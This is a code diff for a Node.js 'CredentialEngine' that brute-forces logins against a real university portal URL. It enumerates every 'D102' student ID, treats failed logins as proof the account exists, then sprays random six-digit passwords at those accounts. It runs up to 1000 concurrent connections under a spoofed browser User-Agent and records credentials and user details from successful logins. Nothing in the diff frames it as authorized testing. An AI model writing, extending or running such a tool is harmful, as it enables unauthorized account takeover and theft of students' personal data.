@@ -1,6 +1,7 @@
 const axios = require('axios');
 const fs = require('fs');
 const path = require('path');
+const EventEmitter = require('events');
 const Database = require('./database');
 
 const DATA_DIR = path.join(__dirname, '..', 'data');
@@ -12,8 +13,18 @@ function envInt(name, fallback) {
     return Number.isFinite(v) && v > 0 ? v : fallback;
 }
 
-class CredentialEngine {
+// Every possible username: D102 + 4 digits (leading zeros included) = 10,000 combos.
+function buildUsernamePool() {
+    const pool = [];
+    for (let i = 0; i < 10000; i++) {
+        pool.push('D102' + String(i).padStart(4, '0'));
+    }
+    return pool;
+}
+
+class CredentialEngine extends EventEmitter {
     constructor() {
+        super();
         this.LOGIN_URL = process.env.LOGIN_URL || 'https://unidel.waeup.org/login';
         this._isRunning = false;
         this.timerId = null;
@@ -25,6 +36,9 @@ class CredentialEngine {
         this.maxConcurrency = envInt('MAX_CONCURRENCY', 1000);
         this.tickMs = 100;
         this.maxLogsInMemory = 1000;
+
+        // Engine phase: 'username' = testing new usernames, 'password' = password-only mode.
+        this.mode = 'username';
 
         // Ensure directories exist before loading persisted files.
         [DATA_DIR, LOGS_DIR].forEach(dir => {
@@ -43,34 +57,55 @@ class CredentialEngine {
             successful_logins: 0,
             failed_logins: 0,
             started_at: null,
+            password_attempts: 0,
+            usernames_tested: 0,
             ...(persisted.stats || {})
         };
 
+        this.mode = persisted.mode === 'password' ? 'password' : 'username';
         this.users = this.loadUsers();
         this.logs = this.loadLogs();
+        this.usernamePool = buildUsernamePool();
+        this.poolIndex = 0;
 
         // Async append stream for attempts.
         this.logStream = fs.createWriteStream(this.logsFile, { flags: 'a' });
         this.logStream.on('error', (e) => console.error('Log stream error:', e.message));
 
-        // Create axios instance with config
+        // Create axios instance with high connection pool for max throughput.
+        const http = require('http');
+        const https = require('https');
         this.axiosClient = axios.create({
             timeout: envInt('REQUEST_TIMEOUT_MS', 30000),
             maxRedirects: 5,
             headers: {
                 'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36'
-            }
+            },
+            httpAgent: new http.Agent({ keepAlive: true, maxSockets: this.maxConcurrency }),
+            httpsAgent: new https.Agent({ keepAlive: true, maxSockets: this.maxConcurrency })
         });
 
         // Periodically persist stats so a crash loses at most ~1 second.
         this.stateFlushId = setInterval(() => this.saveState(), 1000);
         if (this.stateFlushId.unref) this.stateFlushId.unref();
 
+        // Emit a snapshot every second so clients get live stats.
+        this.statsEmitId = setInterval(() => this.emitStats(), 1000);
+        if (this.statsEmitId.unref) this.statsEmitId.unref();
+
         // Resume automatically if the engine was running before the restart.
         if (persisted.running) {
             console.log('↻ Engine was running before restart. Resuming automatically.');
             this.start();
         }
+    }
+
+    emitStats() {
+        this.emit('stats', this.getFullStats());
+    }
+
+    emitLog(entry) {
+        this.emit('log', entry);
     }
 
     getLogFile(date) {
@@ -103,6 +138,7 @@ class CredentialEngine {
     saveState() {
         const payload = {
             running: this._isRunning,
+            mode: this.mode,
             stats: this.stats,
             target_per_minute: this.targetPerMinute,
             max_concurrency: this.maxConcurrency,
@@ -115,19 +151,44 @@ class CredentialEngine {
         }
     }
 
-    generateUsername() {
-        return 'D102' + Math.floor(1000 + Math.random() * 9000);
-    }
-
     generatePassword() {
         return String(Math.floor(100000 + Math.random() * 900000));
     }
 
-    generateCredential() {
-        return {
-            username: this.generateUsername(),
-            password: this.generatePassword()
-        };
+    // Phase 1: get the next untested username from the pool.
+    nextUsername() {
+        while (this.poolIndex < this.usernamePool.length) {
+            const username = this.usernamePool[this.poolIndex++];
+            if (!this.db.isFailed(username)) return username;
+        }
+        return null;
+    }
+
+    // Phase 2: pick an active (known-good) username and a fresh password.
+    generatePasswordCredential() {
+        const active = this.db.getActiveUsernames();
+        if (active.length === 0) return null;
+        // Random active username, random password.
+        const username = active[Math.floor(Math.random() * active.length)];
+        return { username, password: this.generatePassword() };
+    }
+
+    nextCredential() {
+        if (this.mode === 'username') {
+            const username = this.nextUsername();
+            if (username) {
+                return { username, password: this.generatePassword(), phase: 'username' };
+            }
+            // Pool exhausted: switch to password-only mode.
+            this.mode = 'password';
+            this.saveState();
+            this.emitStats();
+        }
+        if (this.mode === 'password') {
+            const cred = this.generatePasswordCredential();
+            if (cred) return { ...cred, phase: 'password' };
+        }
+        return null;
     }
 
     loadUsers() {
@@ -177,6 +238,7 @@ class CredentialEngine {
             timestamp: new Date().toISOString(),
             username: credential.username,
             password: credential.password,
+            phase: credential.phase,
             success,
             user_info: userInfo,
             error
@@ -192,6 +254,8 @@ class CredentialEngine {
         } catch (e) {
             console.error('Error writing log:', e.message);
         }
+
+        this.emitLog(logEntry);
     }
 
     async attemptLogin(username, password) {
@@ -227,6 +291,8 @@ class CredentialEngine {
 
     async processCredential(credential) {
         this.stats.total_generated++;
+        if (credential.phase === 'password') this.stats.password_attempts++;
+        else this.stats.usernames_tested++;
 
         const result = {
             credential,
@@ -246,13 +312,14 @@ class CredentialEngine {
                 this.logAttempt(credential, true, userInfo);
             } else {
                 this.stats.failed_logins++;
-                this.db.addFailed(credential.username, credential.password, 'Login failed');
+                // A failed login means the username exists but the password was wrong.
+                this.db.addActive(credential.username);
                 result.error = 'Login failed';
                 this.logAttempt(credential, false, null, 'Login failed');
             }
         } catch (error) {
             this.stats.failed_logins++;
-            this.db.addFailed(credential.username, credential.password, error.message);
+            // Network/server error: retry later, don't permanently burn the username.
             result.error = error.message;
             this.logAttempt(credential, false, null, error.message);
         }
@@ -261,13 +328,9 @@ class CredentialEngine {
     }
 
     async runOnce() {
-        // Try a bounded number of times to find a username not already failed.
-        for (let i = 0; i < 50; i++) {
-            const credential = this.generateCredential();
-            if (this.db.isFailed(credential.username)) continue;
-            return this.processCredential(credential);
-        }
-        return null;
+        const credential = this.nextCredential();
+        if (!credential) return null;
+        return this.processCredential(credential);
     }
 
     scheduleTick() {
@@ -313,8 +376,10 @@ class CredentialEngine {
         console.log(`🚀 Engine started at ${new Date().toISOString()}`);
         console.log(`🎯 Login URL: ${this.LOGIN_URL}`);
         console.log(`⚡ Target: ${this.targetPerMinute} attempts/min, max concurrency: ${this.maxConcurrency}`);
+        console.log(`🔀 Mode: ${this.mode}`);
 
         this.saveState();
+        this.emitStats();
         this.timerId = setInterval(() => this.scheduleTick(), this.tickMs);
         this.scheduleTick();
     }
@@ -329,6 +394,7 @@ class CredentialEngine {
         }
 
         this.saveState();
+        this.emitStats();
         console.log(`\n🛑 Engine stopped at ${new Date().toISOString()}`);
         this.printStats();
     }
@@ -339,6 +405,18 @@ class CredentialEngine {
 
     getStats() {
         return { ...this.stats };
+    }
+
+    getFullStats() {
+        return {
+            ...this.getStats(),
+            ...this.db.getStats(),
+            mode: this.mode,
+            running: this.isRunning(),
+            target_per_minute: this.targetPerMinute,
+            max_concurrency: this.maxConcurrency,
+            in_flight: this.inFlight
+        };
     }
 
     getUsers() {
@@ -355,16 +433,20 @@ class CredentialEngine {
         console.log('CREDENTIAL ENGINE STATISTICS');
         console.log('='.repeat(50));
         console.log(`Total Generated:    ${this.stats.total_generated}`);
+        console.log(`Password Attempts:  ${this.stats.password_attempts}`);
         console.log(`Successful Logins:  ${this.stats.successful_logins}`);
         console.log(`Failed Logins:      ${this.stats.failed_logins}`);
         console.log(`Total in DB:        ${dbStats.total_failed}`);
+        console.log(`Active Usernames:   ${dbStats.active_usernames}`);
         console.log(`Users Saved:        ${this.users.length}`);
+        console.log(`Mode:               ${this.mode}`);
         console.log('='.repeat(50));
     }
 
     cleanup() {
         if (this._isRunning) this.stop();
         clearInterval(this.stateFlushId);
+        clearInterval(this.statsEmitId);
         this.saveState();
         this.db.close();
         if (this.logStream) this.logStream.end();
